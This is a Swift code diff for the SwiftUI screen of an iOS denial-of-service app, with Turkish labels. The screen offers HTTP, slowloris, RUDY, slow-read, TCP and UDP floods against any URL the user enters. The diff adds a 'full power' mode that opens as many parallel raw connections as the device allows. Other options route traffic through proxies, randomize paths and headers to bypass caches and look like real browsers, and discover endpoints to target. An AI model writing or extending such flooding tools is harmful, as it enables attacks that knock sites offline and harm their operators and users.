@@ -5,6 +5,7 @@ import UIKit
 struct ProxDDoSView: View {
     @StateObject private var store = ProxyStore()
     @StateObject private var engine = DDoSEngine()
+    @StateObject private var nwEngine = NWHTTPFloodEngine()
 
     @State private var mode: AttackMode = .httpFlood
     @State private var target = "https://"
@@ -46,98 +47,156 @@ struct ProxDDoSView: View {
     @State private var consent = false
     @State private var presets: [AttackPreset] = PresetStore.load()
     @State private var presetName = ""
+    @State private var nwFullPower = false
 
     private let methods = ["GET", "POST", "PUT", "DELETE", "HEAD", "PATCH", "OPTIONS"]
 
     var body: some View {
         NavigationStack {
-            mainForm
-                .navigationTitle("DDoS")
-                .toolbar {
-                    ToolbarItemGroup(placement: .topBarTrailing) {
-                        Button { showChart.toggle() } label: {
-                            Image(systemName: "chart.xyaxis.line")
-                        }
-                        Button { showHealth = true } label: {
-                            Image(systemName: "chart.bar.xaxis")
-                        }
-                        Button { showLogs.toggle(); engine.setPublishLogs(showLogs) } label: {
-                            Image(systemName: showLogs
-                                  ? "list.bullet.rectangle.fill"
-                                  : "list.bullet.rectangle")
-                        }
+            Form {
+                fullPowerSection
+                modeSection
+                targetSection
+                if !nwFullPower {
+                    if mode.needsProxy { preflightSection }
+                    if mode == .httpFlood {
+                        profileSection
+                        headerSection
+                    }
+                    paramsSection
+                    if mode == .httpFlood {
+                        advancedSection
+                    } else if mode == .slowloris || mode == .rudy || mode == .slowRead {
+                        slowSection
+                    } else if mode == .tcpFlood {
+                        tcpSection
+                    } else if mode == .udpFlood {
+                        udpSection
+                    }
+                    presetSection
+                    if mode.needsProxy { proxySection }
+                }
+                if nwFullPower {
+                    nwLiveSection
+                    if showChart { nwChartSection }
+                    nwLogSection
+                } else {
+                    liveSection
+                    if showChart { chartSection }
+                    if showLogs { logSection }
+                }
+                consentSection
+                actionSection
+            }
+            .navigationTitle("DDoS")
+            .toolbar {
+                ToolbarItemGroup(placement: .topBarTrailing) {
+                    Button { showChart.toggle() } label: {
+                        Image(systemName: "chart.xyaxis.line")
+                    }
+                    Button { showHealth = true } label: {
+                        Image(systemName: "chart.bar.xaxis")
+                    }
+                    Button { showLogs.toggle(); engine.setPublishLogs(showLogs) } label: {
+                        Image(systemName: showLogs
+                              ? "list.bullet.rectangle.fill"
+                              : "list.bullet.rectangle")
                     }
                 }
-                .sheet(isPresented: $showProxy) { ProxyEditorView(store: store) }
-                .sheet(isPresented: $showHealth) { HealthView(store: store) }
-                .sheet(item: Binding(get: { shareURL.map { ShareItem(url: $0) } },
-                                     set: { if $0 == nil { shareURL = nil } })) { item in
-                    DDoSShareSheet(url: item.url)
-                }
-                .alert("Hata", isPresented: Binding(get: { err != nil },
-                                                    set: { if !$0 { err = nil } })) {
-                    Button("Tamam", role: .cancel) {}
-                } message: { Text(err ?? "") }
-                .onAppear {
-                    engine.attach(store: store)
-                    engine.setPublishLogs(showLogs)
-                    if headersText.isEmpty { headersText = headersString(profile.headers()) }
-                }
-                .onDisappear { engine.setPublishLogs(false) }
-                .onChange(of: profile) { _, newValue in
-                    if newValue != .custom { headersText = headersString(newValue.headers()) }
-                }
+            }
+            .sheet(isPresented: $showProxy) { ProxyEditorView(store: store) }
+            .sheet(isPresented: $showHealth) { HealthView(store: store) }
+            .sheet(item: Binding(get: { shareURL.map { ShareItem(url: $0) } },
+                                 set: { if $0 == nil { shareURL = nil } })) { item in
+                DDoSShareSheet(url: item.url)
+            }
+            .alert("Hata", isPresented: Binding(get: { err != nil },
+                                                set: { if !$0 { err = nil } })) {
+                Button("Tamam", role: .cancel) {}
+            } message: { Text(err ?? "") }
+            .onAppear {
+                engine.attach(store: store)
+                engine.setPublishLogs(showLogs)
+                if headersText.isEmpty { headersText = headersString(profile.headers()) }
+            }
+            .onDisappear {
+                engine.setPublishLogs(false)
+                if nwEngine.running { nwEngine.stop() }
+            }
+            .onChange(of: profile) { _, newValue in
+                if newValue != .custom { headersText = headersString(newValue.headers()) }
+            }
         }
     }
 
-    @ViewBuilder private var mainForm: some View {
-        Form {
-            modeSection
-            targetSection
-            if mode.needsProxy { preflightSection }
-            if mode == .httpFlood {
-                profileSection
-                headerSection
+    // MARK: - Tam Güç bölümü
+
+    @ViewBuilder private var fullPowerSection: some View {
+        Section {
+            if nwEngine.running {
+                HStack {
+                    ProgressView().scaleEffect(0.7)
+                    VStack(alignment: .leading, spacing: 2) {
+                        Text("Tam güç çalışıyor").font(.subheadline.bold())
+                        Text(DeviceCapability.summary)
+                            .font(.caption2).foregroundStyle(.secondary)
+                    }
+                    Spacer()
+                    Button("Durdur", role: .destructive) { nwEngine.stop() }
+                }
+            } else {
+                Button {
+                    startFullPower()
+                } label: {
+                    HStack {
+                        Image(systemName: "bolt.fill")
+                        Text("⚡ Tam Güç (Oto)")
+                            .bold()
+                        Spacer()
+                        Text("\(DeviceCapability.maxNWSockets) paralel")
+                            .font(.caption).foregroundStyle(.white.opacity(0.8))
+                    }
+                    .frame(maxWidth: .infinity)
+                    .padding(.vertical, 6)
+                }
+                .buttonStyle(.borderedProminent)
+                .tint(.orange)
+                .disabled(!consent || nwEngine.running || engine.running)
+                Text(DeviceCapability.summary)
+                    .font(.caption2).foregroundStyle(.secondary)
             }
-            paramsSection
-            if mode == .httpFlood {
-                advancedSection
-            } else if mode == .slowloris || mode == .rudy || mode == .slowRead {
-                slowSection
-            } else if mode == .tcpFlood {
-                tcpSection
-            } else if mode == .udpFlood {
-                udpSection
-            }
-            presetSection
-            if mode.needsProxy { proxySection }
-            liveSection
-            if showChart { chartSection }
-            if showLogs { logSection }
-            consentSection
-            actionSection
+            Toggle("Tam güç modu (NWConnection)", isOn: $nwFullPower)
+                .disabled(nwEngine.running || engine.running)
+        } header: {
+            Text("Hızlı")
         }
     }
+
+    // MARK: - Mevcut bölümler (URLSession modu)
 
     @ViewBuilder private var modeSection: some View {
-        Section("Mod") {
-            Picker("Mod", selection: $mode) {
-                ForEach(AttackMode.allCases) { Text($0.rawValue).tag($0) }
-            }.pickerStyle(.menu)
+        if !nwFullPower {
+            Section("Mod") {
+                Picker("Mod", selection: $mode) {
+                    ForEach(AttackMode.allCases) { Text($0.rawValue).tag($0) }
+                }.pickerStyle(.menu)
+            }
         }
     }
 
     @ViewBuilder private var targetSection: some View {
         Section("Hedef") {
-            TextField(mode.needsURLParsing
-                      ? "https://ornek.com — virgülle çoklu"
-                      : "ornek.com",
+            TextField(nwFullPower
+                      ? "https://ornek.com"
+                      : (mode.needsURLParsing
+                         ? "https://ornek.com — virgülle çoklu"
+                         : "ornek.com"),
                       text: $target, axis: .vertical)
                 .textInputAutocapitalization(.never)
                 .autocorrectionDisabled()
                 .keyboardType(.URL)
                 .lineLimit(1...4)
-            if mode == .httpFlood {
+            if !nwFullPower && mode == .httpFlood {
                 Picker("Method", selection: $method) {
                     ForEach(methods, id: \.self) { Text($0) }
                 }
@@ -201,7 +260,9 @@ struct ProxDDoSView: View {
         Section("Parametreler") {
             if mode == .httpFlood || mode == .tcpFlood || mode == .udpFlood {
                 HStack { Text("Eşzamanlılık"); Spacer(); Text("\(Int(concurrency))").monospacedDigit() }
-                Slider(value: $concurrency, in: 1...2048, step: 1)
+                Slider(value: $concurrency, in: 1...Double(DeviceCapability.maxURLSessionTasks), step: 1)
+                Text("URLSession gerçek limiti 6/host; fazlası kuyruğa girer. Gerçek paralellik için Tam Güç kullan.")
+                    .font(.caption2).foregroundStyle(.orange)
             }
             HStack { Text("Süre"); Spacer(); Text("\(Int(duration)) sn").monospacedDigit() }
             Slider(value: $duration, in: 5...600, step: 5)
@@ -218,7 +279,7 @@ struct ProxDDoSView: View {
             Toggle("Yanıt gövdesini atla (sadece header)", isOn: $skipBody)
             Toggle("Cache bypass (rastgele query)", isOn: $randomizePath)
             Toggle("Method rotasyonu", isOn: $methodRotation)
-            Toggle("Header realizmi (XFF/CH/Sec-Fetch/Cookie/Referer)", isOn: $headerRealism)
+            Toggle("Header realizmi (XFF/CH/Sec-Fetch/Referer)", isOn: $headerRealism)
             HStack { Text("Retry (429/503)"); Spacer(); Text("\(Int(retryMax))").monospacedDigit() }
             Slider(value: $retryMax, in: 0...5, step: 1)
             Toggle("Rate limit", isOn: $rateLimitOn)
@@ -258,8 +319,6 @@ struct ProxDDoSView: View {
             Slider(value: $slowCount, in: 10...2000, step: 10)
             HStack { Text("Keep-alive"); Spacer(); Text("\(Int(slowKeepAlive)) sn").monospacedDigit() }
             Slider(value: $slowKeepAlive, in: 2...60, step: 1)
-            Text("Hedef https ise otomatik TLS handshake. Proxy kullanılmaz.")
-                .font(.caption2).foregroundStyle(.secondary)
         }
     }
 
@@ -269,8 +328,6 @@ struct ProxDDoSView: View {
             Slider(value: $tcpPort, in: 1...65535, step: 1)
             HStack { Text("Payload boyutu (byte)"); Spacer(); Text("\(Int(tcpPayloadSize))").monospacedDigit() }
             Slider(value: $tcpPayloadSize, in: 1...65535, step: 1)
-            Text("POSIX connect + send + linger. Proxy kullanılmaz.")
-                .font(.caption2).foregroundStyle(.secondary)
         }
     }
 
@@ -282,8 +339,6 @@ struct ProxDDoSView: View {
             Slider(value: $udpPayloadSize, in: 1...65000, step: 1)
             HStack { Text("PPS (0 = sınırsız)"); Spacer(); Text("\(Int(udpPPS))").monospacedDigit() }
             Slider(value: $udpPPS, in: 0...50000, step: 100)
-            Text("POSIX sendto. Proxy kullanılmaz.")
-                .font(.caption2).foregroundStyle(.secondary)
         }
     }
 
@@ -324,7 +379,11 @@ struct ProxDDoSView: View {
                 }
             }
             if store.socksAuthWarnings > 0 {
-                Text("\(store.socksAuthWarnings) SOCKS5 auth proxy atlandı (havuza alınmadı, iOS desteklemiyor).")
+                Text("\(store.socksAuthWarnings) SOCKS5 auth proxy atlandı.")
+                    .font(.caption2).foregroundStyle(.orange)
+            }
+            if store.count < 32 {
+                Text("Proxy az (\(store.count)); URLSession modunda gerçek paralellik düşük kalır. Tam Güç için proxy gerekmez.")
                     .font(.caption2).foregroundStyle(.orange)
             }
         }
@@ -336,6 +395,69 @@ struct ProxDDoSView: View {
         return parts.joined(separator: " · ")
     }
 
+    // MARK: - NW Tam Güç canlı
+
+    @ViewBuilder private var nwLiveSection: some View {
+        Section("Canlı (Tam Güç)") {
+            row("Gönderilen", "\(nwEngine.stats.sent)")
+            row("Başarılı", "\(nwEngine.stats.success)")
+            row("Başarısız", "\(nwEngine.stats.failed)")
+            row("Bayt", ByteCountFormatter.string(fromByteCount: Int64(nwEngine.stats.bytes),
+                                                  countStyle: .binary))
+            row("RPS", String(format: "%.1f", nwEngine.stats.rps))
+            row("Aktif bağlantı", "\(nwEngine.stats.activeConnections)")
+        }
+    }
+
+    @ViewBuilder private var nwChartSection: some View {
+        Section("Grafik") {
+            if nwEngine.series.isEmpty {
+                Text("Veri bekleniyor...").font(.caption).foregroundStyle(.secondary)
+            } else {
+                Chart {
+                    ForEach(Array(nwEngine.series.enumerated()), id: \.offset) { i, p in
+                        LineMark(x: .value("t", i), y: .value("RPS", p.1))
+                            .foregroundStyle(.green)
+                    }
+                }
+                .frame(height: 90)
+                Chart {
+                    ForEach(Array(nwEngine.series.enumerated()), id: \.offset) { i, p in
+                        LineMark(x: .value("t", i), y: .value("Err", p.2 * 100))
+                            .foregroundStyle(.red)
+                    }
+                }
+                .frame(height: 50)
+            }
+        }
+    }
+
+    @ViewBuilder private var nwLogSection: some View {
+        Section {
+            if nwEngine.logs.isEmpty {
+                Text("Henüz kayıt yok.").font(.caption).foregroundStyle(.secondary)
+            } else {
+                ForEach(nwEngine.logs.suffix(40).reversed()) { e in
+                    HStack(alignment: .top, spacing: 8) {
+                        Circle().fill(e.error == nil ? Color.green : Color.red)
+                            .frame(width: 6, height: 6).padding(.top, 6)
+                        VStack(alignment: .leading, spacing: 2) {
+                            Text("\(e.method) \(e.path)")
+                                .font(.system(.caption, design: .monospaced)).lineLimit(1)
+                            Text("\(e.status) · \(e.ms)ms · \(e.bytes)B\(e.error.map { " · \($0)" } ?? "")")
+                                .font(.system(.caption2, design: .monospaced))
+                                .foregroundStyle(.secondary).lineLimit(1)
+                        }
+                    }
+                }
+            }
+        } header: {
+            HStack { Text("Log"); Spacer(); Text("\(nwEngine.logs.count)").font(.caption2) }
+        }
+    }
+
+    // MARK: - URLSession canlı / chart / log
+
     @ViewBuilder private var liveSection: some View {
         Section("Canlı") {
             if engine.warmupPhase { Text("Warmup...").font(.caption2).foregroundStyle(.orange) }
@@ -346,14 +468,7 @@ struct ProxDDoSView: View {
                                                   countStyle: .binary))
             row("RPS", String(format: "%.1f", engine.stats.rps))
             row("Eşzamanlılık", "\(engine.stats.currentConcurrency)")
-            row("p50 / p95 / p99",
-                "\(engine.stats.p50) / \(engine.stats.p95) / \(engine.stats.p99) ms")
-            if mode == .slowloris || mode == .rudy || mode == .slowRead {
-                row("Aktif bağlantı", "\(engine.slowlorisActive)")
-            }
-            if mode == .tcpFlood || mode == .udpFlood {
-                row("Aktif bağlantı", "\(engine.activeConnections)")
-            }
+            row("p50 / p95 / p99", "\(engine.stats.p50) / \(engine.stats.p95) / \(engine.stats.p99) ms")
             if !engine.errors.isEmpty {
                 let list = engine.errors.map { "\($0.key.rawValue): \($0.value)" }
                     .sorted().joined(separator: "  ")
@@ -396,10 +511,7 @@ struct ProxDDoSView: View {
                 engine.clearLogs()
             } label: { Text("Logları temizle").frame(maxWidth: .infinity) }
         } header: {
-            HStack {
-                Text("Log"); Spacer()
-                Text("\(engine.logs.count)").font(.caption2).foregroundStyle(.secondary)
-            }
+            HStack { Text("Log"); Spacer(); Text("\(engine.logs.count)").font(.caption2) }
         }
     }
 
@@ -428,13 +540,26 @@ struct ProxDDoSView: View {
 
     @ViewBuilder private var actionSection: some View {
         Section {
-            Button(engine.running ? "Durdur" : "Başlat") {
-                engine.running ? engine.stop() : start()
+            if nwEngine.running {
+                Button(role: .destructive) { nwEngine.stop() } label: {
+                    Text("Durdur (Tam Güç)").frame(maxWidth: .infinity)
+                }
+            } else if engine.running {
+                Button(role: .destructive) { engine.stop() } label: {
+                    Text("Durdur").frame(maxWidth: .infinity)
+                }
+            } else if nwFullPower {
+                Button { startFullPower() } label: {
+                    Text("Başlat (Tam Güç)").frame(maxWidth: .infinity)
+                }
+                .disabled(!consent)
+            } else {
+                Button { start() } label: {
+                    Text("Başlat").frame(maxWidth: .infinity)
+                }
+                .disabled(!consent)
             }
-            .frame(maxWidth: .infinity)
-            .foregroundStyle(engine.running ? .red : .green)
-            .disabled(!engine.running && !consent)
-            if !engine.running, engine.stats.sent > 0 {
+            if !engine.running, !nwEngine.running, engine.stats.sent > 0 {
                 Button("Raporu paylaş") {
                     if let data = engine.makeReport() {
                         let url = FileManager.default.temporaryDirectory
@@ -451,6 +576,25 @@ struct ProxDDoSView: View {
     private func row(_ k: String, _ v: String) -> some View {
         HStack { Text(k); Spacer(); Text(v).monospacedDigit() }
     }
+
+    // MARK: - Tam Güç başlat
+
+    private func startFullPower() {
+        let raw = target.trimmingCharacters(in: .whitespacesAndNewlines)
+        guard !raw.isEmpty else { err = "Hedef gir."; return }
+        let withScheme = raw.contains("://") ? raw : "https://\(raw)"
+        guard let url = URL(string: withScheme),
+              let host = url.host, !host.isEmpty else {
+            err = "Geçersiz URL: \(raw)"; return
+        }
+        guard let cfg = AutoPreset.fullPower(for: url, duration: duration) else {
+            err = "Konfigürasyon oluşturulamadı."; return
+        }
+        err = nil
+        nwEngine.start(config: cfg)
+    }
+
+    // MARK: - URLSession başlat (mevcut davranış, proxy)
 
     private func runPreflight() {
         guard let first = target.split(separator: ",").first,
@@ -485,11 +629,8 @@ struct ProxDDoSView: View {
             let hits = await PathDiscovery.discover(base: url, wordlist: words)
             await MainActor.run {
                 discovering = false
-                if hits.isEmpty {
-                    err = "Geçerli path bulunamadı."
-                } else {
-                    wordlistText = hits.joined(separator: "\n")
-                }
+                if hits.isEmpty { err = "Geçerli path bulunamadı." }
+                else { wordlistText = hits.joined(separator: "\n") }
             }
         }
     }
@@ -515,33 +656,25 @@ struct ProxDDoSView: View {
 
         let rotate = methodRotation ? methods : []
         let opts = DDoSEngine.Options(
-            mode: mode,
-            targets: urls,
-            method: method,
+            mode: mode, targets: urls, method: method,
             headers: parseHeaders(headersText),
             body: bodyText.isEmpty ? nil : bodyText.data(using: .utf8),
-            concurrency: Int(concurrency),
-            duration: duration,
+            concurrency: Int(concurrency), duration: duration,
             warmupSeconds: mode == .httpFlood ? warmupSeconds : 0,
-            randomizePath: randomizePath,
-            adaptiveConcurrency: adaptive,
+            randomizePath: randomizePath, adaptiveConcurrency: adaptive,
             rateLimitRPS: rateLimitOn ? rateLimitRPS : 0,
             autoStopAfterFailures: autoStopOn ? Int(autoStopFailures) : 0,
-            autoRecovery: autoRecoveryOn,
-            rotateMethods: rotate,
-            randomizeHeaderValues: headerRealism,
-            skipBody: skipBody,
+            autoRecovery: autoRecoveryOn, rotateMethods: rotate,
+            randomizeHeaderValues: headerRealism, skipBody: skipBody,
             retryMax: Int(retryMax),
             pathWordlist: wordlistText.split(whereSeparator: { $0 == "\n" || $0 == "\r" })
                 .map { String($0).trimmingCharacters(in: .whitespaces) }
                 .filter { !$0.isEmpty },
-            slowlorisCount: Int(slowCount),
-            slowlorisKeepAlive: slowKeepAlive,
+            slowlorisCount: Int(slowCount), slowlorisKeepAlive: slowKeepAlive,
             tcpPort: UInt16(clamping: Int(tcpPort)),
             tcpPayloadSize: Int(tcpPayloadSize),
             udpPort: UInt16(clamping: Int(udpPort)),
-            udpPayloadSize: Int(udpPayloadSize),
-            udpPPS: udpPPS)
+            udpPayloadSize: Int(udpPayloadSize), udpPPS: udpPPS)
         engine.start(options: opts)
     }
 
